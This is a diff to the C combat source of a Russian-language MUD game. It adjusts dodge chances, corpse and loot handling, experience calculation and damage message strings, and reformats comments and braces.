     { 0,  0,  0,  0,  0,  0,  0,  0,  0,  0,  0,  0, 0 },  /* Zombie  */
-    { 0,  0,  0,  0,  0,  0,  0,  0,  0,  0,  0,  0, 0 }  /* Tigguan */    
+    { 0,  0,  0,  0,  0,  0,  0,  0,  0,  0,  0,  0, 0 }  /* Tigguan */
 };
 
 
@@ -4047,20 +3967,19 @@ static float prof_dodge[MAX_CLASS] =
 /*
  * Check for dodge.
  */
-/* Skill Уворот */
 bool check_dodge(CHAR_DATA *ch, CHAR_DATA *victim)
 {
     int chance = 0;
     OBJ_DATA *shield;
-	int random_chance;
-	char buf[MAX_STRING_LENGTH];
 
-    if (!IS_AWAKE(victim) || (chance = get_skill(victim, gsn_dodge)) < 1) return FALSE;
+    if (!IS_AWAKE(victim) || (chance = get_skill(victim, gsn_dodge)) < 1)
+        return FALSE;
 
-    if (MOUNTED(victim)) return FALSE;
+    if (MOUNTED(victim))
+        return FALSE;
 
     if (!IS_NPC(victim))
-        chance *= prof_dodge[victim->classid];
+        chance *= prof_dodge[victim->class];
 
     if (IS_NPC(victim))
     	chance /= 1.9; /* Some fix */
@@ -4070,14 +3989,12 @@ bool check_dodge(CHAR_DATA *ch, CHAR_DATA *victim)
 	else
     		chance /= 2.2; /* Some fix */
 
-/*Учитываем увертку чаров
-*/
-    chance += (get_curr_stat(victim, STAT_DEX) - get_curr_stat(ch, STAT_DEX)) * 2;   
+//Учитываем увертку чаров
+    chance += (get_curr_stat(victim, STAT_DEX) - get_curr_stat(ch, STAT_DEX)) * 2;
     chance += (ch->size - victim->size);
     chance += (victim->level - ch->level);
 
-/*Учитываем массу щита. Чем тяжелее, тем шанс меньше. Легкий, средний, тяжелый, сверхтяжелый.
-*/
+//Учитываем массу щита. Чем тяжелее, тем шанс меньше. Легкий, средний, тяжелый, сверхтяжелый.
     if ((shield = get_eq_char(victim, WEAR_SHIELD)) != NULL)
         chance -= (1 + shield->weight / 200) * 5;
 
@@ -4087,8 +4004,7 @@ bool check_dodge(CHAR_DATA *ch, CHAR_DATA *victim)
     chance *= is_lycanthrope(victim) ? 1.2 : 1;
     chance *= is_lycanthrope_spirit(victim) ? 1.1 : 1;
 
-/*Вычитаем "попадание" противника
-*/
+//Вычитаем "попадание" противника
     chance -= UMIN(20, GET_HITROLL(ch) / 10);
 
 /*Разбиваем загрузку на 4 части. Легкая, средняя, тяжелая, перегруз.
@@ -4101,17 +4017,15 @@ bool check_dodge(CHAR_DATA *ch, CHAR_DATA *victim)
     if (IS_AFFECTED(victim, AFF_FLYING))
 	chance *= 0.9;
 
-    if (victim->race == RACE_VAMPIRE 
+    if (victim->race == RACE_VAMPIRE
 	&& (!IS_OUTSIDE(ch) || time_info.hour>=20 || time_info.hour<=6))
 	chance *= 1.1;
 
-/*Бонус при сражении раса-раса
-*/
+//Бонус при сражении раса-раса
     if (!IS_NPC(victim) && !IS_NPC(ch))
         chance += race_dodge[victim->race - 1][ch->race - 1];
 
-/*Подвязки к погоде
-*/
+//Подвязки к погоде
     if (IS_OUTSIDE(ch) && weather_info.sky >= SKY_RAINING)
 	chance *= 0.9;
 
@@ -4122,8 +4036,8 @@ bool check_dodge(CHAR_DATA *ch, CHAR_DATA *victim)
 
     chance = UMIN(90, chance);
 
-/*	printf_to_char("{D(Увертка %d){x",victim,chance);
-*/
+//	printf_to_char("{D(Увертка %d){x",victim,chance);
+
     if (number_percent() >= chance)
         return FALSE;
 
@@ -4170,9 +4084,9 @@ bool check_fight_off(CHAR_DATA *ch, CHAR_DATA *victim)
 
 	if (number_percent() < wn)
 	{
-	    act("Ты отбиваешь атаку $N1!", victim, NULL, ch, TO_CHAR);
-	    act("$N отбивает твою атаку!", ch, NULL, victim, TO_CHAR);
-	    act("$N отбивает атаку $n1!", ch, NULL, victim, TO_NOTVICT);
+	    act("{WТы отбиваешь атаку $N1!{x", victim, NULL, ch, TO_CHAR);
+	    act("{W$N отбивает твою атаку!{x", ch, NULL, victim, TO_CHAR);
+	    act("{W$N отбивает атаку $n1!{x", ch, NULL, victim, TO_NOTVICT);
 	    check_improve(victim, ch, gsn_fight_off, TRUE, 2);
 	    affect_strip(victim, gsn_fight_off);
 	    return TRUE;
@@ -4358,10 +4272,9 @@ void create_artifact(CHAR_DATA *ch, OBJ_DATA *corpse)
 int create_ingredient(CHAR_DATA *ch, OBJ_DATA *target, OBJ_DATA *corpse, char *argument)
 {
     OBJ_INDEX_DATA *pObj;
-    int i, j = 0, k=0, ing[INGREDIENT_MAX_VNUM - INGREDIENT_MIN_VNUM],
-	time = time_info.hour, time1, time2, chance = 0, skill = 0;
+    int i, j = 0, k=0, ing[INGREDIENT_MAX_VNUM - INGREDIENT_MIN_VNUM], chance = 0, skill = 0;
     MOB_INDEX_DATA *mob = NULL;
-    
+
     if (target != NULL && corpse != NULL)
 	return 0;
 
@@ -4374,12 +4287,12 @@ int create_ingredient(CHAR_DATA *ch, OBJ_DATA *target, OBJ_DATA *corpse, char *a
 	    if (str_str(pObj->name,argument) != NULL)
 		k++;
 
-	    time1 = pObj->value[0] / 100;
-	    time2 = pObj->value[0] - time1 * 100;
-/*	    if ((time1 < time2 && time1 <= time && time2 > time) == FALSE
-*	    && (time1 > time2 && (time1 <= time || time2 > time)) == FALSE)
-*		continue;
-*/
+	    //time1 = pObj->value[0] / 100;
+	    //time2 = pObj->value[0] - time1 * 100;
+//	    if ((time1 < time2 && time1 <= time && time2 > time) == FALSE
+//	    && (time1 > time2 && (time1 <= time || time2 > time)) == FALSE)
+//		continue;
+
 	    chance = pObj->value[4];
 
 	    if (corpse == NULL && ch != NULL)
@@ -4387,7 +4300,7 @@ int create_ingredient(CHAR_DATA *ch, OBJ_DATA *target, OBJ_DATA *corpse, char *a
 		if (argument[0] != '\0')
 		    chance *= 1.1;
 		else
-		    chance *= 0.9;		
+		    chance *= 0.9;
 
 		chance *= (float)URANGE(70, 30 + skill , 130) / 100;
 		chance += (get_curr_stat(ch, STAT_INT) - 20) * 3;
@@ -4418,7 +4331,7 @@ int create_ingredient(CHAR_DATA *ch, OBJ_DATA *target, OBJ_DATA *corpse, char *a
 		&& pObj->value[2] != 0
 		&& pObj->value[2] == mob->race)
 		    ing[j++] = i;
-	}    
+	}
 
     if (target != NULL)
 	target->enchanted = TRUE;
@@ -4431,7 +4344,7 @@ int create_ingredient(CHAR_DATA *ch, OBJ_DATA *target, OBJ_DATA *corpse, char *a
 	iin = number_range(0, j - 1);
 	if (corpse != NULL)
 	{
-	    obj = create_object(get_obj_index(ing[iin]), 0);	    
+	    obj = create_object(get_obj_index(ing[iin]), 0);
 	    obj->level = corpse->level;
 	    obj_to_obj(obj, corpse);
 	    return 0;
@@ -4474,7 +4387,7 @@ int create_ingredient(CHAR_DATA *ch, OBJ_DATA *target, OBJ_DATA *corpse, char *a
 		affect_to_room(ch->in_room, &af);
 	    }
 	    return 2;
-	}	        
+	}
     }
     else
     {
@@ -4487,28 +4400,24 @@ int create_ingredient(CHAR_DATA *ch, OBJ_DATA *target, OBJ_DATA *corpse, char *a
     	    return 1;
 	}
 	else
-	    send_to_char("Такого ингредиента не существует.\n\r",ch);	
-    }    
+	    send_to_char("Такого ингредиента не существует.\n\r",ch);
+    }
     return 0;
 }
 
 /*
  * Make a corpse out of a character.
- * СОЗДАНИ ТРУПА ПРИ СМЕРТЕ
  */
-/*******************
-* ЛУТ УБИТОГО ЧАРА *
-*******************/
 void make_corpse(CHAR_DATA *ch, CHAR_DATA *killer)
 {
+
     char buf[MAX_STRING_LENGTH];
     OBJ_DATA *corpse;
-				/* ОБЪЕКТ ТРУП */
     OBJ_DATA *obj, *obj_next;
-	
     char *name;
-    bool flag;
-    int num;
+    bool is_droped = FALSE;
+    //bool flag;  variable'flag' set but not used
+    //int num;  variable'num' set but not used
 
     if (IS_NPC(ch))
     {
@@ -4520,6 +4429,16 @@ void make_corpse(CHAR_DATA *ch, CHAR_DATA *killer)
 	    obj_to_obj(create_money(ch->gold, ch->silver, 0), corpse);
 	    ch->gold = 0;
 	    ch->silver = 0;
+	}
+	if (IS_SET(ch->act, ACT_ELITE)) {
+		obj_to_obj(create_money(0, 0, number_range(30, 100)), corpse);
+/* Из ничто и тревожного кабанчика сыпем много бронзы bronze 20210715 */
+		if (ch->pIndexData->vnum == MOB_NICHTO || ch->pIndexData->vnum == MOB_TR_KABAN)
+			obj_to_obj(create_money(0, 0, 500), corpse);
+		if(number_bits(5) == 0) {
+			obj = create_object(get_obj_index(OBJ_VNUM_RUNE_SIGN), 0);
+			obj_to_obj(obj, corpse);
+		}
 	}
 	corpse->cost = 0;
 	corpse->value[4] = ch->pIndexData->vnum;
@@ -4540,7 +4459,7 @@ void make_corpse(CHAR_DATA *ch, CHAR_DATA *killer)
 	    obj_to_obj(create_money(0 , 0, ch->pcdata->bronze), corpse);
 	    ch->gold = 0;
 	    ch->silver = 0;
-	    ch->pcdata->bronze = 0;
+		ch->pcdata->bronze = 0;
 	}
 
 	corpse->cost = 0;
@@ -4560,16 +4479,6 @@ void make_corpse(CHAR_DATA *ch, CHAR_DATA *killer)
     else
 	corpse->value[3] = 0;
 
-/*
-    if (!IS_UNDEAD(ch) && !IS_SET(ch->form, FORM_UNDEAD) && !is_animal(ch))
-    {
-	obj_next = create_object(get_obj_index(OBJ_VNUM_SOUL), 0);
-	obj_next->timer = UMAX(1, ch->level/5);
-	obj_next->level = ch->level;
-	obj_next->value[0] = ch->alignment;
-	obj_to_room(obj_next, ch->in_room);
-    }
-*/
 
     corpse->level = ch->level;
 
@@ -4587,19 +4496,23 @@ void make_corpse(CHAR_DATA *ch, CHAR_DATA *killer)
     free_string(corpse->description);
     corpse->description = str_dup(buf);
 
-    flag = FALSE;
+    //flag = FALSE;  variable'flag' set but not used
+    // поломать вещи персонажа после смерти
+    if (!IS_NPC(ch))
+    {
+        make_worse_condition(ch,0,100,0);
+    }
 
 
-    /* ОДЕТЫЕ ОБЪЕКТЫ ПОДГРУЖАЕМ В ТРУП*/	
     for (obj = ch->carrying; obj != NULL; obj = obj_next)
     {
 	OBJ_DATA *t_obj, *n_obj;
 
 	obj_next = obj->next_content;
 
-	flag = TRUE;
+	//flag = TRUE;  variable'flag' set but not used
 
-	obj_from_char(obj, FALSE);
+
 
 	if (obj->item_type == ITEM_POTION)
 	    obj->timer = number_range(500, 1000);
@@ -4610,32 +4523,37 @@ void make_corpse(CHAR_DATA *ch, CHAR_DATA *killer)
 	REMOVE_BIT(obj->extra_flags, ITEM_VIS_DEATH);
 
 	if (IS_SET(obj->extra_flags, ITEM_INVENTORY))
-	    extract_obj(obj, FALSE, FALSE);
+	    {   obj_from_char(obj, FALSE);
+	        extract_obj(obj, FALSE, FALSE);
+
+	    }
 	else if (IS_SET(obj->extra_flags, ITEM_ROT_DEATH))
-	{
+	{   obj_from_char(obj, FALSE);
 	    for (t_obj = obj->contains; t_obj != NULL; t_obj = n_obj)
 	    {
 		n_obj = t_obj->next_content;
 		obj_from_obj(t_obj);
 
-		if (obj->wear_loc == WEAR_FLOAT)
+		/* if (obj->wear_loc == WEAR_FLOAT)
 		{
 		    act("$p пада$r $x.", ch, t_obj, NULL, TO_ROOM);
 		    obj_to_room(t_obj, ch->in_room);
 		}
 		else
-		    obj_to_obj(t_obj, corpse);
+		    obj_to_obj(t_obj, corpse); */
 	    }
 
 	    extract_obj(obj, TRUE, TRUE);
 	}
-	else if (obj->wear_loc == WEAR_FLOAT || !IS_NULLSTR(obj->owner))
-	{
+	 else if (!IS_NULLSTR(obj->owner))
+	{   obj_from_char(obj, FALSE);
 	    act("$p пада$r $x.", ch, obj, NULL, TO_ROOM);
 	    obj_to_room(obj, ch->in_room);
-	}
+	} 
 	else
 	{
+	  if (IS_NPC(ch) || obj->wear_loc == WEAR_NONE ){
+        obj_from_char(obj, FALSE);
 	    for (t_obj = obj->contains; t_obj != NULL; t_obj = n_obj)
 	    {
 		n_obj = t_obj->next_content;
@@ -4650,12 +4568,34 @@ void make_corpse(CHAR_DATA *ch, CHAR_DATA *killer)
 	    }
 
 	    obj_to_obj(obj, corpse);
+	    }
+	 else {
+          if ((is_droped == FALSE) & (number_range(1,10) > 5))
+               { is_droped = TRUE;
+                 obj_from_char(obj, FALSE);
+	             for (t_obj = obj->contains; t_obj != NULL; t_obj = n_obj)
+	               {
+                    n_obj = t_obj->next_content;
+                    if (!IS_NULLSTR(t_obj->owner))
+                        {
+                            obj_from_obj(t_obj);
+                            act("$p пада$r $x.", ch, t_obj, NULL, TO_ROOM);
+                            obj_to_room(t_obj, ch->in_room);
+                        }
+                      }
+                   obj_to_obj(obj, corpse);
+               }
+            else{
+                  obj->condition = obj->condition - (obj->condition*0.3) ;
+	        }
+        //  make_worse_condition(ch,obj->wear_loc,10000,0);
+         }
 	}
     }
 
     create_artifact(ch, corpse);
 
-    num = create_ingredient(ch, NULL, corpse, "");
+    //num = create_ingredient(ch, NULL, corpse, ""); variable'num' set but not used
 
     obj_to_room(corpse, ch->in_room);
 
@@ -4894,16 +4834,14 @@ void raw_kill(CHAR_DATA *victim, CHAR_DATA *killer, bool is_corpse)
     death_cry(victim);
 
     check_auctions(victim, NULL, "потери его владельцем");
-    
+
     if (victim != killer)
 	recovery_lycanthrope(victim);
 
-    if (!IS_NPC(victim) && (victim->pcdata->temp_RIP > 1))		   
-/*    if (!IS_NPC(victim))
-*/
+    if (!IS_NPC(victim) && (victim->pcdata->temp_RIP > 1))
+//    if (!IS_NPC(victim))
     {
-/*		victim->pcdata->temp_RIP = 0;
-*/
+//		victim->pcdata->temp_RIP = 0;
 		victim->pcdata->temp_RIP = 2;
 		send_to_char("Тебя охватывает сияние и ты ощущаешь себя в храме.\n\r", victim);
 		if (killer && !IS_NPC(killer))
@@ -4914,13 +4852,13 @@ void raw_kill(CHAR_DATA *victim, CHAR_DATA *killer, bool is_corpse)
 	if (is_corpse)
 		if ((!IS_NPC(victim) && !(victim->pcdata->atheist)) || (IS_NPC(victim)))
 		{
-	 		make_corpse(victim, killer);	
+	 		make_corpse(victim, killer);
 		}
     }
     if (IS_NPC(victim))
     {
 	CHAR_DATA *orig;
-        
+
 	victim->pIndexData->killed++;
 	kill_table[URANGE(0, victim->level, MAX_LEVEL-1)].killed++;
 
@@ -4940,7 +4878,7 @@ void raw_kill(CHAR_DATA *victim, CHAR_DATA *killer, bool is_corpse)
 	if (IS_NPC(vch) && is_memory(vch, victim, MEM_ANY))
 	    mob_forget(vch, victim, MEM_ANY);
 
-	if (victim->classid == CLASS_NECROMANT
+	if (victim->class == CLASS_NECROMANT
 	    && IS_NPC(vch)
 	    && vch->master == victim
 	    && IS_AFFECTED(vch, AFF_CHARM)
@@ -4951,7 +4889,7 @@ void raw_kill(CHAR_DATA *victim, CHAR_DATA *killer, bool is_corpse)
 	    extract_char(vch, TRUE);
 	}
     }
-    
+
     for (paf = victim->affected; paf != NULL; paf = paf_next)
     {
 	paf_next = paf->next;
@@ -4959,11 +4897,11 @@ void raw_kill(CHAR_DATA *victim, CHAR_DATA *killer, bool is_corpse)
 	if (paf->type != gsn_gods_curse
     	&& paf->type != gsn_nocast
     	&& paf->bitvector != AFF_GODS_SKILL)
-	{    
+	{
 	    affect_remove(victim, paf);
 	}
     }
-    
+
     extract_char(victim, FALSE);
 
     victim->affected_by	= race_table[victim->race].aff;
@@ -4996,12 +4934,12 @@ void raw_kill(CHAR_DATA *victim, CHAR_DATA *killer, bool is_corpse)
      } */
 
 
-    
+
 	if (!IS_NPC(victim) && (victim->pcdata->atheist))
 	{
 		    char strsave[MAX_INPUT_LENGTH];
 			send_to_char("\n\r\n\r{RПрощай...{x\n\r", victim);
-	    	
+
 			sprintf(strsave, "%s%s", PLAYER_DIR, capitalize(victim->name));
 	    	wiznet("$N удаляется как атеист.", victim, NULL, 0, 0, 0);
 
@@ -5014,9 +4952,9 @@ void raw_kill(CHAR_DATA *victim, CHAR_DATA *killer, bool is_corpse)
 	}
 	else
 	{
-	    save_char_obj(victim, TRUE);		
-	}			   
-	
+	    save_char_obj(victim, TRUE);
+	}
+
 	return;
 }
 
@@ -5129,11 +5067,11 @@ void group_gain(CHAR_DATA *ch, CHAR_DATA *victim)
 	    send_to_char("{WУ ТЕБЯ ВКЛЮЧЕН РЕЖИМ, КОГДА ТЫ НЕ ПОЛУЧАЕШЬ ОПЫТА!{x\n\r", gch_orig);
 	}
 
-	if (!IS_NPC(ch) && ch->level >= 29 && ch->pcdata->successed == 0 )
+/* 	if (!IS_NPC(ch) && ch->level >= 29 && ch->pcdata->successed == 0 )
 	{
 		send_to_char("Ты не получаешь опыта, пока не пройдешь одобрение у Богов. Набери {y? одобрение{x.\n\r", gch_orig);
 		xp = 0;
-	}
+	} */
 
 	if (gch_orig->race == victim->race)
 	{
@@ -5143,7 +5081,7 @@ void group_gain(CHAR_DATA *ch, CHAR_DATA *victim)
 		xp = 0;
 	    }
 	}
-	else 
+	else
 	{
 	    if (!is_compatible_races(victim, gch_orig, TRUE))
 	    {
@@ -5257,7 +5195,7 @@ int xp_compute(CHAR_DATA *gch, CHAR_DATA *victim, int total_levels,
     /* do alignment computations */
 
     if (!IS_SET(victim->act, ACT_NOALIGN) && use_time &&
-	!(!IS_NPC(gch) && IS_NPC(victim) && gch->pcdata->questmob == victim->pIndexData->vnum)) /* Не менять алигн за квестовых мобов*/
+	!(!IS_NPC(gch) && IS_NPC(victim) && gch->pcdata->questmob == victim->pIndexData->vnum)) // Не менять алигн за квестовых мобов
     {
 	int fix, align = gch->alignment - victim->alignment;
 
@@ -5277,10 +5215,10 @@ int xp_compute(CHAR_DATA *gch, CHAR_DATA *victim, int total_levels,
 
 	gch->alignment = URANGE(-1000, gch->alignment, 1000);
 
-	if (class_table[gch->classid].valid_align == ALIGN_GOOD && gch->alignment < 0)
+	if (class_table[gch->class].valid_align == ALIGN_GOOD && gch->alignment < 0)
 	    gch->alignment = 0;
 
-	if (class_table[gch->classid].valid_align == ALIGN_EVIL && gch->alignment > 0)
+	if (class_table[gch->class].valid_align == ALIGN_EVIL && gch->alignment > 0)
 	    gch->alignment = 0;
     }
 
@@ -5385,7 +5323,7 @@ int xp_compute(CHAR_DATA *gch, CHAR_DATA *victim, int total_levels,
     if (use_time)
     {
 	time_per_level = 4 * (gch->played + (int)(current_time - gch->logon))
-	    / (3600 * (gch->level > 0) ? gch->level : 1);
+	    / (3600 * ((gch->level > 0) ? gch->level : 1));
 
 	time_per_level = URANGE(2, time_per_level, 12);
 	if (gch->level < 15)  /* make it a curve */
@@ -5408,26 +5346,13 @@ int xp_compute(CHAR_DATA *gch, CHAR_DATA *victim, int total_levels,
     }
 
     /* randomize the rewards */
-    /*xp = number_range (xp * 3/5, xp * 5/3);*/
+    xp = number_range (xp * 3/4, xp * 5/4);
 
-  xp = number_range (xp * 3/4, xp * 4/3);
+//делаем постоянное утроение
+    xp *= 2.75;
 
-/*делаем постоянное утроение
-*/
-    /*xp *= 2.75;*/
-
-    xp *= 8;
-
-/* утроение от имм квеста - не даем бешенного х27, чуток уменьшаем*/
-    if (immquest.is_quest){
-		xp *= immquest.double_exp;
-		xp = xp*2/3;						/*  11,6      17,5 */
-    }
-
-	/*ДЛЯ 51 ЛВЛ СИЛЬНО УСЛОЖНЯЕМ ПРОКАЧКУ ЭКСПЫ*/
-	if (gch->level >50){
-		xp /= 3;
-	};
+    if (immquest.is_quest)
+	xp *= immquest.double_exp;
 
     return xp;
 }
@@ -5508,6 +5433,12 @@ void dam_message(CHAR_DATA *ch, CHAR_DATA *victim, int dam, int dt,
 	vp = " очень сильно бьет";
 	vx = ", очень сильно раня,";
     }
+    else if (dam <=  32)
+    {
+	vs = " кромсаешь";
+	vp = " кромсает";
+	vx = ", кромсая,";
+    }
     else if (dam <=  36)
     {
 	vs = " потрошишь";
@@ -5532,71 +5463,77 @@ void dam_message(CHAR_DATA *ch, CHAR_DATA *victim, int dam, int dt,
 	vp = " расчленяет";
 	vx = ", расчленяя,";
     }
-    else if (dam <=  56)
+    else if (dam <=  54)
     {
-	vs = " ИСТРЕБЛЯЕШЬ";
-	vp = " ИСТРЕБЛЯЕТ";
-	vx = ", ИСТРЕБЛЯЯ,";
+	vs = " * ИСТРЕБЛЯЕШЬ *";
+	vp = " * ИСТРЕБЛЯЕТ *";
+	vx = " * ИСТРЕБЛЯЯ *";
     }
-    else if (dam <=  60)
+    else if (dam <=  62)
     {
-	vs = " *** СОКРУШАЕШЬ ***";
-	vp = " *** СОКРУШАЕТ ***";
-	vx = " *** СОКРУШАЯ ***";
+	vs = " ** СОКРУШАЕШЬ **";
+	vp = " ** СОКРУШАЕТ **";
+	vx = " ** СОКРУШАЯ **";
     }
-    else if (dam <=  75)
+    else if (dam <=  74)
     {
 	vs = " *** ИСКАЛЕЧИВАЕШЬ ***";
 	vp = " *** ИСКАЛЕЧИВАЕТ ***";
 	vx = " *** ИСКАЛЕЧИВАЯ ***";
     }
-    else if (dam <= 100)
+    else if (dam <= 90)
     {
-	vs = " === УНИЧТОЖАЕШЬ ===";
-	vp = " === УНИЧТОЖАЕТ ===";
-	vx = " === УНИЧТОЖАЯ ===";
+	vs = " > УНИЧТОЖАЕШЬ <";
+	vp = " > УНИЧТОЖАЕТ <";
+	vx = " > УНИЧТОЖАЯ <";
     }
-    else if (dam <= 125)
+    else if (dam <= 114)
     {
-	vs = " >>> ИЗНИЧТОЖАЕШЬ <<<";
-	vp = " >>> ИЗНИЧТОЖАЕТ <<<";
-	vx = " >>> ИЗНИЧТОЖАЯ <<<";
+	vs = " >> ИЗНИЧТОЖАЕШЬ <<";
+	vp = " >> ИЗНИЧТОЖАЕТ <<";
+	vx = " >> ИЗНИЧТОЖАЯ <<";
     }
     else if (dam <= 150)
     {
-	vs = " <<< СТИРАЕШЬ В ПОРОШОК >>>";
-	vp = " <<< СТИРАЕТ В ПОРОШОК >>>";
-	vx = " <<< СТИРАЯ В ПОРОШОК >>>";
+	vs = " >>> СТИРАЕШЬ В ПОРОШОК <<<";
+	vp = " >>> СТИРАЕТ В ПОРОШОК <<<";
+	vx = " >>> СТИРАЯ В ПОРОШОК <<<";
     }
-    else if (dam <= 250)
+    else if (dam <= 204)
     {
-	vs = ", делая НЕМЫСЛИМЫЕ ВЕЩИ, поражаешь";
-	vp = ", делая НЕМЫСЛИМЫЕ ВЕЩИ, поражает";
-	vx = ", делая НЕМЫСЛИМЫЕ ВЕЩИ, ";
+	vs = ", {wразмазывая ПО СТЕНКЕ{x, поражаешь";
+	vp = ", {wразмазывая ПО СТЕНКЕ{x, поражает";
+	vx = ", {wразмазывая ПО СТЕНКЕ{x,";
     }
-    else if (dam <= 400)
+    else if (dam <= 285)
+    {
+	vs = ", {yделая НЕМЫСЛИМЫЕ ВЕЩИ{x, поражаешь";
+	vp = ", {yделая НЕМЫСЛИМЫЕ ВЕЩИ{x, поражает";
+	vx = ", {yделая НЕМЫСЛИМЫЕ ВЕЩИ{x,";
+    }
+    else if (dam <= 406)
     {
 	vs = ", {Yраздирая ПЛОТЬ НА КУСКИ{x, поражаешь";
 	vp = ", {Yраздирая ПЛОТЬ НА КУСКИ{x, поражает";
-	vx = ", {Yраздирая ПЛОТЬ НА КУСКИ{x, ";
+	vx = ", {Yраздирая ПЛОТЬ НА КУСКИ{x,";
     }
-    else if (dam <= 700)
+    else if (dam <= 588)
     {
-	vs = ", обретая {WСИЛУ {rРАЗРУШИТЕЛЯ{x, поражаешь";
-	vp = ", обретая {WСИЛУ {rРАЗРУШИТЕЛЯ{x, поражает";
-	vx = ", обретая {WСИЛУ {rРАЗРУШИТЕЛЯ{x, ";
+	vs = ", {Wобретая СИЛУ РАЗРУШИТЕЛЯ{x, поражаешь";
+	vp = ", {Wобретая СИЛУ РАЗРУШИТЕЛЯ{x, поражает";
+	vx = ", {Wобретая СИЛУ РАЗРУШИТЕЛЯ{x,";
     }
-    else if (dam <= 1000)
+    else if (dam <= 861)
     {
-	vs = ", обретая {WСИЛУ {RАРМАГЕДДОНА{x, поражаешь";
-	vp = ", обретая {WСИЛУ {RАРМАГЕДДОНА{x, поражает";
-	vx = ", обретая {WСИЛУ {RАРМАГЕДДОНА{x, ";
+	vs = ", {rобретая СИЛУ АРМАГЕДДОНА{x, поражаешь";
+	vp = ", {rобретая СИЛУ АРМАГЕДДОНА{x, поражает";
+	vx = ", {rобретая СИЛУ АРМАГЕДДОНА{x,";
     }
     else
     {
-	vs = ", раздирая {RПЛОТЬ НА КУСКИ{x, поражаешь";
-	vp = ", раздирая {RПЛОТЬ НА КУСКИ{x, поражает";
-	vx = ", раздирая {RПЛОТЬ НА КУСКИ{x, ";
+	vs = ", {Rстирая с лица земли{x, поражаешь";
+	vp = ", {Rстирая с лица земли{x, поражает";
+	vx = ", {Rстирая с лица земли{x,";
     }
 
     punct   = (dam <= 25) ? '.' : '!';
@@ -5720,17 +5657,17 @@ void dam_message(CHAR_DATA *ch, CHAR_DATA *victim, int dam, int dt,
 	const char *you, *to, *miss, *oth, *oth_case;
 	int16_t  oc;
 
-	if (is_lycanthrope(ch) 
+	if (is_lycanthrope(ch)
 	    && ((paf = affect_find(ch->affected, gsn_claws)) != NULL)
 	    && ((att = attack_lookup_dam (paf->bitvector)) != 0)
 	    && ch->mana > 5)
-	{    
+	{
 	    you = attack_table[att].msg_you;
 	    to  = attack_table[att].msg_other;
 	    miss= attack_table[att].msg_miss_you;
 	    oth = attack_table[att].msg_miss_other;
 	    oth_case = attack_table[att].miss_other_case;
-	    oc	= 4;	
+	    oc	= 4;
 	}
 	else
 	{
@@ -5763,8 +5700,8 @@ void dam_message(CHAR_DATA *ch, CHAR_DATA *victim, int dam, int dt,
 	{
 	    if (number_percent() < 65 && oth)
 	    {
-		/* XXX
-		                sprintf(buf1, "$p $n1 %s $N1%c{x", miss, punct);
+		// XXX
+		/*                sprintf(buf1, "$p $n1 %s $N1%c{x", miss, punct);
 		 sprintf(buf2, "$p %s $N1%c{x", miss, punct);
 		 sprintf(buf3, "$p $n1 %s тебя%c{x", miss, punct);*/
 		sprintf(buf1, oth,  oth_case);
@@ -5815,10 +5752,6 @@ void dam_message(CHAR_DATA *ch, CHAR_DATA *victim, int dam, int dt,
  * Disarm a creature.
  * Caller must check for successful attack.
  */
- 
- /**************
- * ОБЕЗОРУЖИТЬ *
- **************/
 void disarm(CHAR_DATA *ch, CHAR_DATA *victim, bool secondary)
 {
     OBJ_DATA *obj, *obj1;
@@ -5880,12 +5813,12 @@ void do_berserk(CHAR_DATA *ch, char *argument)
     if ((chance = get_skill(ch, gsn_berserk)) < 1
 		|| (IS_NPC(ch) && !IS_SET(ch->off_flags, OFF_BERSERK))
 		|| (!IS_NPC(ch)
-    	&&  ch->level < skill_table[gsn_berserk].skill_level[ch->classid]))
+    	&&  ch->level < skill_table[gsn_berserk].skill_level[ch->class]))
     {
 		send_to_char("Твое лицо наливается кровью, но ничего не происходит.\n\r", ch);
 		return;
-    }  
-    
+    }
+
     if (IS_AFFECTED(ch, AFF_BERSERK) || is_affected(ch, gsn_berserk))
     {
 		send_to_char("Ты уже чувствуешь себя как бык, увидевший красную тряпку.\n\r", ch);
@@ -5904,8 +5837,7 @@ void do_berserk(CHAR_DATA *ch, char *argument)
 		return;
     }
 
-    /*Новое. Сохраняем значение прокачки умения
-    */
+    //Новое. Сохраняем значение прокачки умения
     chance2 = chance;
 
     /* modifiers */
@@ -5947,7 +5879,7 @@ void do_berserk(CHAR_DATA *ch, char *argument)
     		    send_to_char("{5Ты впадаешь в бешенство!{x\n\r", ch);
     		    act("{5$n впадает в бешенство!{x", ch, NULL, NULL, TO_ROOM);
 		}
-		
+
 		check_improve(ch, NULL, gsn_berserk, TRUE, 2);
 
 		af.where = TO_AFFECTS;
@@ -5972,9 +5904,8 @@ void do_berserk(CHAR_DATA *ch, char *argument)
 		af.location = APPLY_AC;
 		affect_to_char(ch, &af);
 
-/*Новое. С вероятностью половины прокаченного умения убираем эффекты
-*корни, очарование 
-*/
+//Новое. С вероятностью половины прокаченного умения убираем эффекты
+//корни, очарование
 		if (number_percent() < chance2 / 2)
 		{
          	    if  (!IS_NPC(ch)&& IS_AFFECTED(ch, AFF_CHARM))
@@ -5986,8 +5917,8 @@ void do_berserk(CHAR_DATA *ch, char *argument)
 			ch->master = NULL;
     			ch->leader = NULL;
 		    }
-			
-		    if  (IS_AFFECTED(ch, AFF_ROOTS)) 
+
+		    if  (IS_AFFECTED(ch, AFF_ROOTS))
           	    {
   			send_to_char("{WВ порыве дикой ярости, ты разрываешь корни, опутывающие твои ноги!{x\n\r", ch);
         		act("{W$n в дикой ярости разрывает корни, опутывающие $s ноги!{x", ch, NULL, NULL, TO_ROOM);
@@ -6007,10 +5938,6 @@ void do_berserk(CHAR_DATA *ch, char *argument)
     }
 }
 
-
-/********
-* ТОЛЧОК
-*********/
 void do_bash(CHAR_DATA *ch, char *argument)
 {
     char arg[MAX_INPUT_LENGTH];
@@ -6085,7 +6012,9 @@ void do_bash(CHAR_DATA *ch, char *argument)
     }
 
     if (is_safe(ch, victim))
+	{
 	return;
+	}
 
     /*    if (IS_NPC(victim) &&
      victim->fighting != NULL &&
@@ -6096,7 +6025,9 @@ void do_bash(CHAR_DATA *ch, char *argument)
      }  */
 
     if (check_charmees(ch, victim))
+	{
 	return;
+	}
 
     /* modifiers */
 
@@ -6107,9 +6038,13 @@ void do_bash(CHAR_DATA *ch, char *argument)
     chance -= (get_carry_weight(victim) + (ride ? get_carry_weight(ride) : 0))/ 200;
 
     if (ch->size < victim->size)
+	{
 	chance += (ch->size - victim->size) * 20;
+	}
     else
+	{
 	chance += (ch->size - victim->size) * 10;
+	}
 
     /* stats */
     chance += 2 * (get_curr_stat(ch, STAT_DEX) - get_curr_stat(victim, STAT_DEX));
